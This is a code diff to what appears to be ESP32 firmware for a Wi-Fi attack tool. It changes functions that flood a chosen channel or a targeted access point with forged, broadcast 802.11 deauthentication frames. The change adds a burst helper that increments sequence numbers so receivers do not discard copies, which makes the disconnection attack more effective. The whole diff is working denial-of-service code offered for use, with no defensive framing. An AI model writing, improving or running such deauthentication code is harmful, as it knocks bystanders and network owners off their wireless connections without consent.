@@ -121,6 +121,21 @@ static bool wtPollSerialToken(const char *token, char *buf, size_t bufSize, size
     return false;
 }
 
+// Send 3 deauth frames with incrementing 12-bit 802.11 sequence numbers so
+// receivers do not drop burst copies as duplicates, counting only ESP_OK TX.
+static void wtSendDeauthBurst(uint8_t frame[sizeof(deauth_frame_default)], uint16_t &seq,
+                              unsigned long &outFrames) {
+    for (int i = 0; i < 3; i++) {
+        uint16_t sc = (uint16_t)((seq++ & 0x0FFFU) << 4);
+        frame[22] = (uint8_t)(sc & 0xFF);
+        frame[23] = (uint8_t)(sc >> 8);
+        if (wifiRawTx(WIFI_IF_AP, frame, sizeof(deauth_frame_default)) == ESP_OK) {
+            outFrames++;
+        }
+        vTaskDelay(pdMS_TO_TICKS(1));
+    }
+}
+
 bool wtDeauthChannel(uint8_t channel, uint16_t seconds, unsigned long &outFrames) {
     outFrames = 0;
     if (channel < 1 || channel > WT_SPECTRUM_WIFI_CHANNELS) return false;
@@ -169,6 +184,7 @@ bool wtDeauthChannel(uint8_t channel, uint16_t seconds, unsigned long &outFrames
     const uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
     unsigned long deadline = millis() + (unsigned long)seconds * 1000UL;
     int slot = 0;
+    uint16_t seq = 0;
     char brkBuf[24] = {0};
     size_t brkLen = 0;
     while ((long)(millis() - deadline) < 0) {
@@ -178,8 +194,7 @@ bool wtDeauthChannel(uint8_t channel, uint16_t seconds, unsigned long &outFrames
         memcpy(&deauth_frame[4], broadcast, 6); // destination: broadcast client
         memcpy(&deauth_frame[10], bssid, 6);    // transmitter / source
         memcpy(&deauth_frame[16], bssid, 6);    // BSSID
-        send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
-        outFrames += 3;                         // send_raw_frame sends three copies
+        wtSendDeauthBurst(deauth_frame, seq, outFrames);
         vTaskDelay(pdMS_TO_TICKS(2));
     }
 
@@ -214,6 +229,7 @@ bool wtDeauthTarget(const uint8_t bssid[6], uint8_t channel, uint16_t seconds, u
     memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
     const uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
     unsigned long deadline = millis() + (unsigned long)seconds * 1000UL;
+    uint16_t seq = 0;
     char brkBuf[24] = {0};
     size_t brkLen = 0;
     while ((long)(millis() - deadline) < 0) {
@@ -221,8 +237,7 @@ bool wtDeauthTarget(const uint8_t bssid[6], uint8_t channel, uint16_t seconds, u
         memcpy(&deauth_frame[4], broadcast, 6);
         memcpy(&deauth_frame[10], bssid, 6);
         memcpy(&deauth_frame[16], bssid, 6);
-        send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
-        outFrames += 3;
+        wtSendDeauthBurst(deauth_frame, seq, outFrames);
         vTaskDelay(pdMS_TO_TICKS(5));
     }
 
